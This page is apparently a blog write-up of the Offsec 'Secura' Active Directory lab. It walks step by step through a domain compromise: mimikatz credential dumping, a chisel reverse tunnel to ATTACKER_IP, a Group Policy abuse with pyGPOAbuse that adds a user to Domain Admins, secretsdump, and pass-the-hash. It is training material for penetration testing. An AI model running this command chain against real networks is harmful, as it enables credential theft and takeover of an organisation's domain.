@@ -1,0 +1,381 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="description" content="Offensive security writeup — penetration testing lab walkthrough.">
+    <meta name="keywords" content="penetration testing, pentesting, OSCP, TryHackMe, cybersecurity, ethical hacking">
+    <meta name="author" content="Darkstar">
+    <meta name="robots" content="index, follow">
+    <title>Secura - Offsec - Walkthrough — Darkstar</title>
+    <link rel="icon" href="/favicon.svg" type="image/svg+xml">
+
+    <script src="../../../assets/js/theme.js"></script>
+    <link rel="stylesheet" href="../../../assets/css/writeup.css">
+    <link rel="stylesheet" href="../../../assets/css/global.css">
+    <link rel="stylesheet" href="../../../assets/css/index.css">
+    <link rel="stylesheet" href="../../../assets/css/code.css">
+    <link rel="stylesheet" href="../../../assets/css/explain.css">
+
+    <script src="../../../assets/js/nav.js" defer></script>
+    <script src="../../../assets/js/footer.js" defer></script>
+    <script src="../../../assets/js/zoomer.js" defer></script>
+    <script src="../../../assets/js/writeup.js" defer></script>
+</head>
+<body>
+    <!-- Site header is injected by assets/js/nav.js -->
+    <main>
+        <article class="writeup">
+            <div class="lab-header">
+                <h1 class="lab-title">Secura - Offsec - Walkthrough</h1>
+
+                <ul class="lab-meta">
+                    <li><strong>Date</strong> 2026-09-30</li>
+                    <li><strong>Platform</strong> Offsec</li>
+                    <li><strong>Difficulty</strong> Medium</li>
+                    <li><strong>Team</strong> <span class="team-badge red">Red Team</span></li>
+                    <li><strong>Link</strong> <a href="https://portal.offsec.com/machine/challenge-0-secura-185133/overview" target="_blank" rel="noopener noreferrer">Open Lab ↗</a></li>
+                    <li><strong>Tags</strong> <span class="tag">AD</span> <span class="tag">MySQL</span> <span class="tag">Windows</span> <span class="tag">GPO</span></li>
+                </ul>
+            </div>
+
+            <section class="writeup-section">
+                <h2 class="section-title">Summary</h2>
+
+                <p>We begin with assumed-breach credentials for the user "Eric.Wallows" These credentials have local administrator rights on <b>secure.secura.yzx</b>, giving us administrative access immediately upon authentication. We run mimikatz to extract stored credentials from memory, recovering the plaintext password of the "apache" user, which lets us log in over WinRM to <b>era.secura.yzx</b>. There we find a MySQL service accessible only on localhost. We create a port-forwarding rule with chisel to reach it from our Kali box, and its creds table reveals two sets of credentials: the local administrator of era, and the domain user "charlotte." With BloodHound we see that charlotte has WriteDacl over the Default Domain Policy GPO, allowing us to modify it. We abuse this with pyGPOAbuse to inject a scheduled task that adds charlotte to the Domain Admins group. Now a Domain Admin, we run secretsdump to extract the Administrator NTLM hash and leverage a pass-the-hash attack to log in over WinRM as Administrator on dc01.secura.yzx.</p>
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">Enumeration</h2>
+
+                <p>We have to enumerate three machines. Lets scan them all with nmap:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="sudo nmap -p- -T4 -A 192.168.241.95-97">└─$ sudo nmap -p- -T4 -A 192.168.241.95-97</code></pre>
+</div>
+                <div class="command-wrapper output-block">
+    <div class="output-label">sudo nmap -p- -T4 -A 192.168.241.95-97</div>
+    <pre><code data-copy-content="└─$ sudo nmap -p- -T4 -A 192.168.241.95-97&#10;Starting Nmap 7.99 ( https://nmap.org )&#10;Nmap scan report for 192.168.241.95&#10;Host is up (0.066s latency).&#10;Not shown: 65508 closed tcp ports (reset)&#10;PORT      STATE SERVICE         VERSION&#10;135/tcp   open  msrpc           Microsoft Windows RPC&#10;139/tcp   open  netbios-ssn     Microsoft Windows netbios-ssn&#10;445/tcp   open  microsoft-ds?&#10;3389/tcp  open  ms-wbt-server   Microsoft Terminal Services&#10;| ssl-cert: Subject: commonName=secure.secura.yzx&#10;| rdp-ntlm-info:&#10;|   Target_Name: SECURA&#10;|   NetBIOS_Domain_Name: SECURA&#10;|   NetBIOS_Computer_Name: SECURE&#10;|   DNS_Domain_Name: secura.yzx&#10;|   DNS_Computer_Name: secure.secura.yzx&#10;|   DNS_Tree_Name: secura.yzx&#10;|   Product_Version: 10.0.19041&#10;5001/tcp  open  commplex-link?&#10;| fingerprint-strings:&#10;|   SIPOptions:&#10;|     HTTP/1.1 200 OK&#10;|     Content-Type: text/html; charset=ISO-8859-1&#10;|     Content-Length: 132&#10;|_    MAINSERVER_RESPONSE:&lt;serverinfo method=&quot;setserverinfo&quot; mainserver=&quot;5001&quot; webserver=&quot;44444&quot; pxyname=&quot;192.168.45.163&quot; startpage=&quot;&quot;/&gt;&#10;5040/tcp  open  unknown&#10;5985/tcp  open  http            Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)&#10;|_http-title: Not Found&#10;|_http-server-header: Microsoft-HTTPAPI/2.0&#10;5986/tcp  open  ssl/wsmans?&#10;| ssl-cert: Subject: commonName=Cloudbase-Init WinRM&#10;| tls-alpn:&#10;|   h2&#10;|_  http/1.1&#10;7680/tcp  open  pando-pub?&#10;8443/tcp  open  ssl/https-alt   AppManager&#10;&#10;| ssl-cert: Subject: commonName=APPLICATIONSMANAGER/organizationName=WebNMS/stateOrProvinceName=Pleasanton/countryName=US&#10;|_http-server-header: AppManager&#10;|_http-title: Site doesn't have a title (text/html).&#10;12000/tcp open  cce4x?&#10;44444/tcp open  cognex-dataman?&#10;47001/tcp open  http            Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)&#10;|_http-server-header: Microsoft-HTTPAPI/2.0&#10;|_http-title: Not Found&#10;49664/tcp open  msrpc           Microsoft Windows RPC&#10;49665/tcp open  msrpc           Microsoft Windows RPC&#10;49666/tcp open  msrpc           Microsoft Windows RPC&#10;49667/tcp open  msrpc           Microsoft Windows RPC&#10;49668/tcp open  msrpc           Microsoft Windows RPC&#10;49669/tcp open  msrpc           Microsoft Windows RPC&#10;49670/tcp open  msrpc           Microsoft Windows RPC&#10;49671/tcp open  msrpc           Microsoft Windows RPC&#10;49672/tcp open  msrpc           Microsoft Windows RPC&#10;49675/tcp open  tcpwrapped&#10;49698/tcp open  java-rmi        Java RMI&#10;49752/tcp open  unknown&#10;58302/tcp open  unknown&#10;| fingerprint-strings:&#10;|   SMBProgNeg, X11Probe, ms-sql-s:&#10;|_    CLOSE_SESSION&#10;58303/tcp open  unknown&#10;| fingerprint-strings:&#10;|   Kerberos, SMBProgNeg, ms-sql-s:&#10;|_    CLOSE_SESSION&#10;&#10;&#10;Network Distance: 4 hops&#10;Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows&#10;&#10;Host script results:&#10;| smb2-security-mode:&#10;|   3.1.1:&#10;|_    Message signing enabled but not required&#10;| smb2-time:&#10;|_  start_date: N/A&#10;&#10;&#10;Nmap scan report for 192.168.241.96&#10;Host is up (0.066s latency).&#10;Not shown: 65518 closed tcp ports (reset)&#10;PORT      STATE SERVICE       VERSION&#10;135/tcp   open  msrpc         Microsoft Windows RPC&#10;139/tcp   open  netbios-ssn   Microsoft Windows netbios-ssn&#10;445/tcp   open  microsoft-ds?&#10;3306/tcp  open  mysql         MariaDB 10.3.24 or later (unauthorized)&#10;5040/tcp  open  unknown&#10;5985/tcp  open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)&#10;|_http-title: Not Found&#10;|_http-server-header: Microsoft-HTTPAPI/2.0&#10;5986/tcp  open  ssl/wsmans?&#10;| ssl-cert: Subject: commonName=Cloudbase-Init WinRM&#10;| tls-alpn:&#10;|   h2&#10;|_  http/1.1&#10;7680/tcp  open  pando-pub?&#10;47001/tcp open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)&#10;|_http-server-header: Microsoft-HTTPAPI/2.0&#10;|_http-title: Not Found&#10;49664/tcp open  msrpc         Microsoft Windows RPC&#10;49665/tcp open  msrpc         Microsoft Windows RPC&#10;49666/tcp open  msrpc         Microsoft Windows RPC&#10;49667/tcp open  msrpc         Microsoft Windows RPC&#10;49668/tcp open  msrpc         Microsoft Windows RPC&#10;49669/tcp open  msrpc         Microsoft Windows RPC&#10;49670/tcp open  msrpc         Microsoft Windows RPC&#10;49671/tcp open  msrpc         Microsoft Windows RPC&#10;&#10;&#10;Network Distance: 4 hops&#10;Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows&#10;&#10;Host script results:&#10;| smb2-time:&#10;|_  start_date: N/A&#10;| smb2-security-mode:&#10;|   3.1.1:&#10;|_    Message signing enabled but not required&#10;&#10;&#10;&#10;Nmap scan report for 192.168.241.97&#10;Host is up (0.066s latency).&#10;Not shown: 65514 filtered tcp ports (no-response)&#10;PORT      STATE SERVICE      VERSION&#10;53/tcp    open  domain       Simple DNS Plus&#10;88/tcp    open  kerberos-sec Microsoft Windows Kerberos&#10;135/tcp   open  msrpc        Microsoft Windows RPC&#10;139/tcp   open  netbios-ssn  Microsoft Windows netbios-ssn&#10;389/tcp   open  ldap         Microsoft Windows Active Directory LDAP (Domain: secura.yzx, Site: Default-First-Site-Name)&#10;445/tcp   open  microsoft-ds Windows Server 2016 Standard 14393 microsoft-ds (workgroup: SECURA)&#10;464/tcp   open  kpasswd5?&#10;593/tcp   open  ncacn_http   Microsoft Windows RPC over HTTP 1.0&#10;636/tcp   open  ldapssl?&#10;3268/tcp  open  ldap         Microsoft Windows Active Directory LDAP (Domain: secura.yzx, Site: Default-First-Site-Name)&#10;3269/tcp  open  tcpwrapped&#10;5985/tcp  open  http         Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)&#10;|_http-server-header: Microsoft-HTTPAPI/2.0&#10;|_http-title: Not Found&#10;5986/tcp  open  ssl/wsmans?&#10;| ssl-cert: Subject: commonName=Cloudbase-Init WinRM&#10;| tls-alpn:&#10;|   h2&#10;|_  http/1.1&#10;9389/tcp  open  mc-nmf       .NET Message Framing&#10;49665/tcp open  msrpc        Microsoft Windows RPC&#10;49666/tcp open  msrpc        Microsoft Windows RPC&#10;49668/tcp open  msrpc        Microsoft Windows RPC&#10;49673/tcp open  ncacn_http   Microsoft Windows RPC over HTTP 1.0&#10;49674/tcp open  msrpc        Microsoft Windows RPC&#10;49675/tcp open  msrpc        Microsoft Windows RPC&#10;49705/tcp open  msrpc        Microsoft Windows RPC&#10;Warning: OSScan results may be unreliable because we could not find at least 1 open and 1 closed port&#10;Device type: general purpose&#10;Running (JUST GUESSING): Microsoft Windows 2016|2012 (87%)&#10;OS CPE: cpe:/o:microsoft:windows_server_2016 cpe:/o:microsoft:windows_server_2012:r2&#10;Aggressive OS guesses: Microsoft Windows Server 2016 (87%), Microsoft Windows Server 2012 R2 (85%)&#10;No exact OS matches for host (test conditions non-ideal).&#10;Network Distance: 4 hops&#10;Service Info: Host: DC01; OS: Windows; CPE: cpe:/o:microsoft:windows&#10;&#10;Host script results:&#10;| smb2-security-mode:&#10;|   3.1.1:&#10;|_    Message signing enabled and required&#10;| smb-security-mode:&#10;|   account_used: guest&#10;|   authentication_level: user&#10;|   challenge_response: supported&#10;|_  message_signing: required&#10;|_clock-skew: mean: 4s, deviation: 9s, median: 0s&#10;| smb-os-discovery:&#10;|   OS: Windows Server 2016 Standard 14393 (Windows Server 2016 Standard 6.3)&#10;|   Computer name: dc01&#10;|   NetBIOS computer name: DC01\x00&#10;|   Domain name: secura.yzx&#10;|   Forest name: secura.yzx&#10;|   FQDN: dc01.secura.yzx&#10;&#10;&#10;Post-scan script results:&#10;| clock-skew:&#10;|   0s:&#10;|     192.168.241.95&#10;|     192.168.241.97&#10;|_    192.168.241.96&#10;OS and Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .&#10;Nmap done: 3 IP addresses (3 hosts up) scanned in 368.60 seconds">└─$ sudo nmap -p- -T4 -A 192.168.241.95-97
+Starting Nmap 7.99 ( https://nmap.org )
+Nmap scan report for 192.168.241.95
+Host is up (0.066s latency).
+Not shown: 65508 closed tcp ports (reset)
+PORT      STATE SERVICE         VERSION
+135/tcp   open  msrpc           Microsoft Windows RPC
+139/tcp   open  netbios-ssn     Microsoft Windows netbios-ssn
+445/tcp   open  microsoft-ds?
+3389/tcp  open  ms-wbt-server   Microsoft Terminal Services
+| ssl-cert: Subject: commonName=secure.secura.yzx
+| rdp-ntlm-info:
+|   Target_Name: SECURA
+|   NetBIOS_Domain_Name: SECURA
+|   NetBIOS_Computer_Name: SECURE
+|   DNS_Domain_Name: secura.yzx
+|   DNS_Computer_Name: secure.secura.yzx
+|   DNS_Tree_Name: secura.yzx
+|   Product_Version: 10.0.19041
+5001/tcp  open  commplex-link?
+| fingerprint-strings:
+|   SIPOptions:
+|     HTTP/1.1 200 OK
+|     Content-Type: text/html; charset=ISO-8859-1
+|     Content-Length: 132
+|_    MAINSERVER_RESPONSE:&lt;serverinfo method=&quot;setserverinfo&quot; mainserver=&quot;5001&quot; webserver=&quot;44444&quot; pxyname=&quot;192.168.45.163&quot; startpage=&quot;&quot;/&gt;
+5040/tcp  open  unknown
+5985/tcp  open  http            Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+|_http-title: Not Found
+|_http-server-header: Microsoft-HTTPAPI/2.0
+5986/tcp  open  ssl/wsmans?
+| ssl-cert: Subject: commonName=Cloudbase-Init WinRM
+| tls-alpn:
+|   h2
+|_  http/1.1
+7680/tcp  open  pando-pub?
+8443/tcp  open  ssl/https-alt   AppManager
+
+| ssl-cert: Subject: commonName=APPLICATIONSMANAGER/organizationName=WebNMS/stateOrProvinceName=Pleasanton/countryName=US
+|_http-server-header: AppManager
+|_http-title: Site doesn't have a title (text/html).
+12000/tcp open  cce4x?
+44444/tcp open  cognex-dataman?
+47001/tcp open  http            Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+|_http-server-header: Microsoft-HTTPAPI/2.0
+|_http-title: Not Found
+49664/tcp open  msrpc           Microsoft Windows RPC
+49665/tcp open  msrpc           Microsoft Windows RPC
+49666/tcp open  msrpc           Microsoft Windows RPC
+49667/tcp open  msrpc           Microsoft Windows RPC
+49668/tcp open  msrpc           Microsoft Windows RPC
+49669/tcp open  msrpc           Microsoft Windows RPC
+49670/tcp open  msrpc           Microsoft Windows RPC
+49671/tcp open  msrpc           Microsoft Windows RPC
+49672/tcp open  msrpc           Microsoft Windows RPC
+49675/tcp open  tcpwrapped
+49698/tcp open  java-rmi        Java RMI
+49752/tcp open  unknown
+58302/tcp open  unknown
+| fingerprint-strings:
+|   SMBProgNeg, X11Probe, ms-sql-s:
+|_    CLOSE_SESSION
+58303/tcp open  unknown
+| fingerprint-strings:
+|   Kerberos, SMBProgNeg, ms-sql-s:
+|_    CLOSE_SESSION
+
+
+Network Distance: 4 hops
+Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
+
+Host script results:
+| smb2-security-mode:
+|   3.1.1:
+|_    Message signing enabled but not required
+| smb2-time:
+|_  start_date: N/A
+
+
+Nmap scan report for 192.168.241.96
+Host is up (0.066s latency).
+Not shown: 65518 closed tcp ports (reset)
+PORT      STATE SERVICE       VERSION
+135/tcp   open  msrpc         Microsoft Windows RPC
+139/tcp   open  netbios-ssn   Microsoft Windows netbios-ssn
+445/tcp   open  microsoft-ds?
+3306/tcp  open  mysql         MariaDB 10.3.24 or later (unauthorized)
+5040/tcp  open  unknown
+5985/tcp  open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+|_http-title: Not Found
+|_http-server-header: Microsoft-HTTPAPI/2.0
+5986/tcp  open  ssl/wsmans?
+| ssl-cert: Subject: commonName=Cloudbase-Init WinRM
+| tls-alpn:
+|   h2
+|_  http/1.1
+7680/tcp  open  pando-pub?
+47001/tcp open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+|_http-server-header: Microsoft-HTTPAPI/2.0
+|_http-title: Not Found
+49664/tcp open  msrpc         Microsoft Windows RPC
+49665/tcp open  msrpc         Microsoft Windows RPC
+49666/tcp open  msrpc         Microsoft Windows RPC
+49667/tcp open  msrpc         Microsoft Windows RPC
+49668/tcp open  msrpc         Microsoft Windows RPC
+49669/tcp open  msrpc         Microsoft Windows RPC
+49670/tcp open  msrpc         Microsoft Windows RPC
+49671/tcp open  msrpc         Microsoft Windows RPC
+
+
+Network Distance: 4 hops
+Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
+
+Host script results:
+| smb2-time:
+|_  start_date: N/A
+| smb2-security-mode:
+|   3.1.1:
+|_    Message signing enabled but not required
+
+
+
+Nmap scan report for 192.168.241.97
+Host is up (0.066s latency).
+Not shown: 65514 filtered tcp ports (no-response)
+PORT      STATE SERVICE      VERSION
+53/tcp    open  domain       Simple DNS Plus
+88/tcp    open  kerberos-sec Microsoft Windows Kerberos
+135/tcp   open  msrpc        Microsoft Windows RPC
+139/tcp   open  netbios-ssn  Microsoft Windows netbios-ssn
+389/tcp   open  ldap         Microsoft Windows Active Directory LDAP (Domain: secura.yzx, Site: Default-First-Site-Name)
+445/tcp   open  microsoft-ds Windows Server 2016 Standard 14393 microsoft-ds (workgroup: SECURA)
+464/tcp   open  kpasswd5?
+593/tcp   open  ncacn_http   Microsoft Windows RPC over HTTP 1.0
+636/tcp   open  ldapssl?
+3268/tcp  open  ldap         Microsoft Windows Active Directory LDAP (Domain: secura.yzx, Site: Default-First-Site-Name)
+3269/tcp  open  tcpwrapped
+5985/tcp  open  http         Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+|_http-server-header: Microsoft-HTTPAPI/2.0
+|_http-title: Not Found
+5986/tcp  open  ssl/wsmans?
+| ssl-cert: Subject: commonName=Cloudbase-Init WinRM
+| tls-alpn:
+|   h2
+|_  http/1.1
+9389/tcp  open  mc-nmf       .NET Message Framing
+49665/tcp open  msrpc        Microsoft Windows RPC
+49666/tcp open  msrpc        Microsoft Windows RPC
+49668/tcp open  msrpc        Microsoft Windows RPC
+49673/tcp open  ncacn_http   Microsoft Windows RPC over HTTP 1.0
+49674/tcp open  msrpc        Microsoft Windows RPC
+49675/tcp open  msrpc        Microsoft Windows RPC
+49705/tcp open  msrpc        Microsoft Windows RPC
+Warning: OSScan results may be unreliable because we could not find at least 1 open and 1 closed port
+Device type: general purpose
+Running (JUST GUESSING): Microsoft Windows 2016|2012 (87%)
+OS CPE: cpe:/o:microsoft:windows_server_2016 cpe:/o:microsoft:windows_server_2012:r2
+Aggressive OS guesses: Microsoft Windows Server 2016 (87%), Microsoft Windows Server 2012 R2 (85%)
+No exact OS matches for host (test conditions non-ideal).
+Network Distance: 4 hops
+Service Info: Host: DC01; OS: Windows; CPE: cpe:/o:microsoft:windows
+
+Host script results:
+| smb2-security-mode:
+|   3.1.1:
+|_    Message signing enabled and required
+| smb-security-mode:
+|   account_used: guest
+|   authentication_level: user
+|   challenge_response: supported
+|_  message_signing: required
+|_clock-skew: mean: 4s, deviation: 9s, median: 0s
+| smb-os-discovery:
+|   OS: Windows Server 2016 Standard 14393 (Windows Server 2016 Standard 6.3)
+|   Computer name: dc01
+|   NetBIOS computer name: DC01\x00
+|   Domain name: secura.yzx
+|   Forest name: secura.yzx
+|   FQDN: dc01.secura.yzx
+
+
+Post-scan script results:
+| clock-skew:
+|   0s:
+|     192.168.241.95
+|     192.168.241.97
+|_    192.168.241.96
+OS and Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 3 IP addresses (3 hosts up) scanned in 368.60 seconds</code></pre>
+</div>
+                <p>Add <b>secure.secura.yzx</b> and <b>dc01.secura.yzx</b> to /etc/hosts.</p>
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">secure.secura.yzx</h2>
+
+                <p>I logged in over WinRM as the user "Eric.Wallows" on secure.secura.yzx:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="evil-winrm -i secure.secura.yzx -u 'Eric.Wallows' -p 'EricLikesRunning800'">└─$ evil-winrm -i secure.secura.yzx -u 'Eric.Wallows' -p 'EricLikesRunning800'</code></pre>
+</div>
+                <p>"whoami /priv" shows that we're local admin on secure.secura.yzx:</p>
+                <img src="images/privs.png" class="lab-image zoomable" alt="">
+                <p>Therefore we can get the first flag immediately:</p>
+                <img src="images/FirstFlag.png" class="lab-image zoomable" alt="">
+                <p>I transferred mimikatz.exe to the machine and dumped multiple hashes from memory. Because we're in a non-interactive Evil-WinRM session, we chain the mimikatz commands into a single command:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content=".\mimikatz.exe &quot;privilege::debug&quot; &quot;sekurlsa::logonpasswords&quot; &quot;exit&quot;">└─$ .\mimikatz.exe &quot;privilege::debug&quot; &quot;sekurlsa::logonpasswords&quot; &quot;exit&quot;</code></pre>
+</div>
+                <p>This shows the plaintext password of user "apache":</p>
+                <img src="images/apacheUser-1.png" class="lab-image zoomable" alt="">
+                <p>Logging in over RDP, we run PowerView (Get-NetComputer) to enumerate the domain-joined machines, which reveals the full environment including our next target, era.secura.yzx:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="xfreerdp /u:Eric.Wallows /p:EricLikesRunning800 /v:secure.secura.yzx">└─$ xfreerdp /u:Eric.Wallows /p:EricLikesRunning800 /v:secure.secura.yzx</code></pre>
+</div>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="Get-NetComputer | select operatingsystem,dnshostname">└─$ Get-NetComputer | select operatingsystem,dnshostname</code></pre>
+</div>
+                <img src="images/era.png" class="lab-image zoomable" alt="">
+                <p>So we add <b>era.secura.yzx</b> to /etc/hosts as well.</p>
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">era.secura.yzx</h2>
+
+                <p>We log in over Evil-WinRM as "apache" with the password recovered from mimikatz. Although we land in the "C:\Users\apache.ERA" folder, whoami confirms we're era\apache.</p>
+                <p>As seen in the nmap output of 192.168.x.96, there is a MySQL service running on the target. I tried to access it from my kali machine by executing:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="mysql -u root -h 192.168.x.96 --skip-ssl">└─$ mysql -u root -h 192.168.x.96 --skip-ssl</code></pre>
+</div>
+                <p>But this didn't work. So, 15 hours later I decided to try and port forward that MySQL service to my kali machine, so that I could access it "locally". I transferred "Chisel" to the active WinRM session.
+<br>
+First on kali:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="chisel server -p 8001 --reverse">└─$ chisel server -p 8001 --reverse</code></pre>
+</div>
+                <p>Then in Evil-WinRM:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content=".\chisel.exe client ATTACKER_IP:8001 R:3306:127.0.0.1:3306">└─$ .\chisel.exe client ATTACKER_IP:8001 R:3306:127.0.0.1:3306</code></pre>
+</div>
+                <p>The port should be forwarded and accessible from kali. Execute the following command:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="mysql -u root -h 127.0.0.1 --skip-ssl">└─$ mysql -u root -h 127.0.0.1 --skip-ssl</code></pre>
+</div>
+                <img src="images/creds-1.png" class="lab-image zoomable" alt="">
+                <p>As you can see, the command succeeded. Pretty embarrassing that it took me 15 hours to try port forwarding...
+<br>
+Anyway, as you can see there is a "creds" database.
+So I accessed its data:
+</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="use creds;">└─$ use creds;</code></pre>
+</div>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="show tables;">└─$ show tables;</code></pre>
+</div>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="select * from creds;">└─$ select * from creds;</code></pre>
+</div>
+                <img src="images/foundcreds.png" class="lab-image zoomable" alt="">
+                <p>Two user credentials came to daylight: Administrator and Charlotte. Administrator is local admin on <b>era.secura.yzx</b>, Charlotte is a domain user on the DC.</p>
+                <p>We log into Evil-WinRM as the local Administrator on <b>era.secura.yzx</b>:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="evil-winrm -i era.secura.yzx -u administrator -p 'Al.?'">└─$ evil-winrm -i era.secura.yzx -u administrator -p 'Al.?'</code></pre>
+</div>
+                <p>And then retrieve the admin flag:</p>
+                <img src="images/adminflag.png" class="lab-image zoomable" alt="">
+                <p>And since we're admin, we can get the flag from the apache user as well:</p>
+                <img src="images/helicopterflag.png" class="lab-image zoomable" alt="">
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">DC01.SECURA.YZX</h2>
+
+                <p>First we enumerate charlotte on dc01:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="nxc winrm dc01.secura.yzx -u 'charlotte' -p 'Ga.!'">└─$ nxc winrm dc01.secura.yzx -u 'charlotte' -p 'Ga.!'</code></pre>
+</div>
+                <img src="images/pwned-1.png" class="lab-image zoomable" alt="">
+                <p>We can log in as Charlotte on the DC using winRM,
+lets do so:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="evil-winrm -i 192.168.205.96 -u administrator -p 'Al.?'">└─$ evil-winrm -i 192.168.205.96 -u administrator -p 'Al.?'</code></pre>
+</div>
+                <p>We grab Charlottes flag:</p>
+                <img src="images/charFlag.png" class="lab-image zoomable" alt="">
+                <p>After a while I decided to run bloodhound-python to craft a scheme of the current network:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="bloodhound-python -u 'Eric.Wallows' -p 'EricLikesRunning800' -d secura.yzx -dc dc01.secura.yzx -ns 192.168.x.97 -c All --zip">└─$ bloodhound-python -u 'Eric.Wallows' -p 'EricLikesRunning800' -d secura.yzx -dc dc01.secura.yzx -ns 192.168.x.97 -c All --zip</code></pre>
+</div>
+                <p>Then inside bloodhound, after having imported the data, I executed the following cypher to find any principal with rights to modify a GPO:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="MATCH p=(n)-[:GenericWrite|GenericAll|WriteDacl|WriteOwner|Owns]-&gt;(g:GPO) RETURN p">└─$ MATCH p=(n)-[:GenericWrite|GenericAll|WriteDacl|WriteOwner|Owns]-&gt;(g:GPO) RETURN p</code></pre>
+</div>
+                <p>It returned the following:</p>
+                <img src="images/GPO.png" class="lab-image zoomable" alt="">
+                <p>Charlotte has <b>WriteDacl</b> over the Default Domain Policy, meaning she can modify the GPO's permissions to grant herself full edit rights over it. With edit rights, we can add a scheduled task to the GPO to add Charlotte to the Domain Admins group. We can do so using <a target="_black" href="https://github.com/Hackndo/pyGPOAbuse">pyGPOAbuse</a>:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="python3 pygpoabuse.py secura.yzx/charlotte:'Game2On4.!' -gpo-id 'GPO_ID_HERE' -dc-ip 192.168.x.97 -powershell -command &quot;net group 'Domain Admins' charlotte /add&quot; -taskname 'Update' -f">└─$ python3 pygpoabuse.py secura.yzx/charlotte:'Game2On4.!' -gpo-id 'GPO_ID_HERE' -dc-ip 192.168.x.97 -powershell -command &quot;net group 'Domain Admins' charlotte /add&quot; -taskname 'Update' -f</code></pre>
+</div>
+                <p>You can find the GPO-id using the following command:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="nxc ldap dc01.secura.yzx -u charlotte -p 'Ga.!' --query &quot;(objectClass=groupPolicyContainer)&quot; &quot;cn displayname&quot;">└─$ nxc ldap dc01.secura.yzx -u charlotte -p 'Ga.!' --query &quot;(objectClass=groupPolicyContainer)&quot; &quot;cn displayname&quot;</code></pre>
+</div>
+                <img src="images/GPOID-1.png" class="lab-image zoomable" alt="">
+                <p>Because this is a Domain Controller, it refreshes Group Policy every 5 minutes, so within a few minutes the DC applies our modified GPO. When it fires it should add Charlotte to Domain Admins.</p>
+                <img src="images/scheduledTaskAdded-2.png" class="lab-image zoomable" alt="">
+                <p>After 5 minutes Charlotte is being added to the Domain Admins. However, we are still unable to access any folder from the Administrator user. 
+<br>
+So I ran secretsdump and grabbed the Administrator NTLM hash.</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="impacket-secretsdump charlotte@dc01.secura.yzx">└─$ impacket-secretsdump charlotte@dc01.secura.yzx</code></pre>
+</div>
+                <img src="images/NTLM-1.png" class="lab-image zoomable" alt="">
+                <p>Then we can use pass-the-hash to log in as Administrator over winrm:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="evil-winrm -i 192.168.205.97 -u Administrator -H NTLM_HASH_HERE">└─$ evil-winrm -i 192.168.205.97 -u Administrator -H NTLM_HASH_HERE</code></pre>
+</div>
+                <p>I got an Evil-WinRM session as Administrator on the Domain Controller, and was able to get the last flag:</p>
+                <img src="images/last.png" class="lab-image zoomable" alt="">
+                <p>That's it, we got full Domain Admin. I hope that you, just like me, learned something new today. Have a nice rest of your day.</p>
+            </section>
+        </article>
+    </main>
+
+    <footer>
+        Copyleft &copy; <span id="year"></span> &nbsp;·&nbsp; Darkstar
+    </footer>
+</body>
+</html>
